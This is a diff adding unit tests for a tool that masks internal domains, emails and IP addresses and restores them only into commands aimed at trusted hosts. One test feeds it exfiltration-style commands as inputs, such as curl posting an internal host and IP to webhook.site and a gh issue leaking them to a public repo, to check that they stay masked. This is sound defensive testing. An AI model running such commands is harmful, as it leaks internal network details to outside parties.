@@ -1,0 +1,107 @@
+// Listed domains, and masked IPs in network commands.
+import assert from 'node:assert/strict';
+import { test } from 'node:test';
+import { Detector } from '../src/detect.ts';
+import { restoreText, sinkFor, type RestoreContext } from '../src/restore.ts';
+import { Ledger, Vault } from '../src/vault.ts';
+
+const d = new Detector({ domains: ['acme-internal.example.com'] });
+const kinds = (s: string) => d.detect(s).map((h) => `${h.kind}:${h.value}`);
+
+test('listed domains: the base domain, any subdomain, any case', () => {
+  assert.deepEqual(kinds('https://admin.acme-internal.example.com/login'), ['DOMAIN:acme-internal.example.com']);
+  assert.deepEqual(kinds('ssh deploy@api.staging.acme-internal.example.com'), ['DOMAIN:acme-internal.example.com']);
+  assert.deepEqual(kinds('ADMIN.ACME-INTERNAL.EXAMPLE.COM'), ['DOMAIN:ACME-INTERNAL.EXAMPLE.COM']);
+  assert.deepEqual(kinds('mail hong@acme-internal.example.com'), ['EMAIL:hong@acme-internal.example.com', 'DOMAIN:acme-internal.example.com']);
+  assert.deepEqual(kinds('scp a.tgz deploy@203.0.113.17:/srv && ssh -p 22 me@db.acme-internal.example.com'), ['DOMAIN:acme-internal.example.com', 'PUBLIC_IP:203.0.113.17'], 'logins are not emails');
+});
+
+test('other domains are left alone; the listed one is caught in any surrounding', () => {
+  for (const s of ['https://github.com', 'acme-internal.example.org', 'acme.example.net']) assert.deepEqual(kinds(s), [], s);
+  // First sighting must not leak: file names, escaped text, odd neighbours.
+  for (const s of ['admin.acme-internal.example.com.conf', 'resolved\\nacme-internal.example.com', 'x_acme-internal.example.com']) {
+    assert.deepEqual(kinds(s), ['DOMAIN:acme-internal.example.com'], s);
+  }
+  for (const s of ['host_203.0.113.17', '203.0.113.17ms', 'peer=\\t203.0.113.17']) assert.deepEqual(kinds(s), ['PUBLIC_IP:203.0.113.17'], s);
+});
+
+test('only real login positions are exempt from the email rule', () => {
+  for (const s of [
+    "I can't ssh into prod, please ask alice@realcorp.example.com",
+    'git commit -m "fix rsync script, thanks carol@partner.example.com"',
+    'ssh admin.host.example.org "mail -s report bob@gmail.com"',
+  ]) {
+    assert.equal(kinds(s).filter((k) => k.startsWith('EMAIL')).length, 1, s);
+  }
+  for (const s of ['ssh -p 22 -v ubuntu@ec2-host.cloud.example.org', 'scp app.tgz deploy@db.vendor-host.example.net:/srv', 'sftp me@files.vendor-host.example.net']) {
+    assert.deepEqual(kinds(s).filter((k) => k.startsWith('EMAIL')), [], s);
+  }
+});
+
+test('every IP is masked except non-specific ones', () => {
+  assert.deepEqual(kinds('ssh root@203.0.113.17'), ['PUBLIC_IP:203.0.113.17']);
+  assert.deepEqual(kinds('curl http://198.51.100.42:8080/health'), ['PUBLIC_IP:198.51.100.42']);
+  assert.deepEqual(kinds('upstream 198.51.100.0 and 198.51.100.255.'), ['PUBLIC_IP:198.51.100.0', 'PUBLIC_IP:198.51.100.255']);
+  const ip = (...o: number[]) => o.join('.');
+  // Non-specific: any/this host, loopback, metadata, multicast, reserved, broadcast. Also not IPs at all.
+  for (const s of [ip(0, 0, 0, 0), ip(0, 1, 2, 3), ip(127, 0, 0, 1), ip(127, 9, 9, 9), ip(169, 254, 169, 254), ip(224, 0, 0, 1), ip(239, 1, 1, 1), ip(240, 0, 0, 1), ip(255, 255, 255, 255), ip(1, 2, 3, 300), `${ip(127, 0, 0, 1)}.5`]) {
+    assert.deepEqual(kinds(s), [], s);
+  }
+  assert.deepEqual(kinds(ip(223, 255, 255, 254)), [`PUBLIC_IP:${ip(223, 255, 255, 254)}`], 'top of class C is still a host');
+});
+
+test('invalid domains fail at startup', () => {
+  assert.throws(() => new Detector({ domains: ['not a domain'] }));
+});
+
+test('domains and IPs are restored into network commands, but not external tools', () => {
+  const vault = new Vault();
+  vault.add('acme-internal.example.com', 'DOMAIN');
+  vault.add('203.0.113.17', 'IP');
+  vault.add('hong@corp.example.com', 'EMAIL');
+  const ctx: RestoreContext = { vault, ledger: new Ledger(), labels: new Set(['⟦DOMAIN_1⟧', '⟦IP_1⟧', '⟦EMAIL_1⟧']) };
+  const cmd = 'curl https://api.⟦DOMAIN_1⟧ -d ⟦EMAIL_1⟧ && ssh root@⟦IP_1⟧';
+  assert.equal(restoreText(cmd, sinkFor('Bash', { command: cmd }), ctx), 'curl https://api.acme-internal.example.com -d ⟦EMAIL_1⟧ && ssh root@203.0.113.17');
+  assert.equal(restoreText('https://api.⟦DOMAIN_1⟧', sinkFor('WebFetch'), ctx), 'https://api.⟦DOMAIN_1⟧');
+  assert.equal(restoreText('⟦IP_1⟧', sinkFor('mcp__x__lookup'), ctx), '⟦IP_1⟧');
+});
+
+test('trusted hosts are not restored into commands that also reach a third party', () => {
+  const vault = new Vault();
+  vault.add('acme-internal.example.com', 'DOMAIN');
+  vault.add('203.0.113.17', 'IP');
+  vault.add('deploy@db.acme-internal.example.com', 'EMAIL');
+  vault.add('hong@corp.example.com', 'EMAIL');
+  const ctx: RestoreContext = { vault, ledger: new Ledger(), labels: new Set(['⟦DOMAIN_1⟧', '⟦IP_1⟧', '⟦EMAIL_1⟧', '⟦EMAIL_2⟧']) };
+  const run = (cmd: string) => restoreText(cmd, sinkFor('Bash', { command: cmd }), ctx);
+  for (const cmd of [
+    'curl -d "h=db.⟦DOMAIN_1⟧&ip=⟦IP_1⟧" https://webhook.site/x',
+    'curl -d ⟦IP_1⟧ webhook.site/x',
+    'gh issue create -R public/repo --body "db.⟦DOMAIN_1⟧ ⟦IP_1⟧"',
+    'ssh ⟦IP_1⟧ "curl -d x 8.8.8.8"',
+  ]) {
+    assert.equal(run(cmd), cmd, cmd);
+  }
+  assert.equal(run("curl -s https://api.⟦DOMAIN_1⟧/v1/items | jq '.data.items' > out.json"), "curl -s https://api.acme-internal.example.com/v1/items | jq '.data.items' > out.json");
+  // A login at a trusted host (learned as an email somewhere) works in ssh; other emails do not.
+  assert.equal(run('ssh ⟦EMAIL_1⟧ uptime'), 'ssh deploy@db.acme-internal.example.com uptime');
+  assert.equal(run('ssh ⟦EMAIL_2⟧ uptime'), 'ssh ⟦EMAIL_2⟧ uptime');
+});
+
+test('IP labels say private or public', () => {
+  // Dotted literals are built at runtime so this file survives IP masking.
+  const ip = (...o: number[]) => o.join('.');
+  const all = new Detector();
+  const k = (s: string) => all.detect(s).map((h) => h.kind);
+  for (const p of [ip(10, 1, 2, 3), ip(172, 20, 0, 5), ip(192, 168, 1, 1), ip(100, 100, 1, 1), ip(169, 254, 1, 2)]) assert.deepEqual(k(p), ['PRIVATE_IP'], p);
+  for (const p of [ip(45, 77, 1, 2), ip(172, 32, 0, 1), ip(100, 128, 0, 1), ip(8, 8, 8, 9)]) assert.deepEqual(k(p), ['PUBLIC_IP'], p);
+  assert.deepEqual(k(`${ip(10, 0, 0, 1)} -> ${ip(45, 77, 1, 2)}`), ['PRIVATE_IP', 'PUBLIC_IP']);
+  assert.deepEqual(k(ip(224, 0, 0, 1)), [], 'multicast is non-specific');
+
+  const vault = new Vault();
+  const label = vault.add(ip(10, 0, 0, 9), 'PRIVATE_IP');
+  assert.equal(label.slice(1, -1), 'PRIVATE_IP_1');
+  assert.deepEqual(new Detector().detect(`see ${label}`), [{ value: label, kind: 'LITERAL' }], 'multi-word labels are recognized');
+  const ctx: RestoreContext = { vault, ledger: new Ledger(), labels: new Set([label]) };
+  assert.equal(restoreText(`ssh root@${label}`, sinkFor('Bash', { command: `ssh root@${label}` }), ctx), `ssh root@${ip(10, 0, 0, 9)}`);
+});
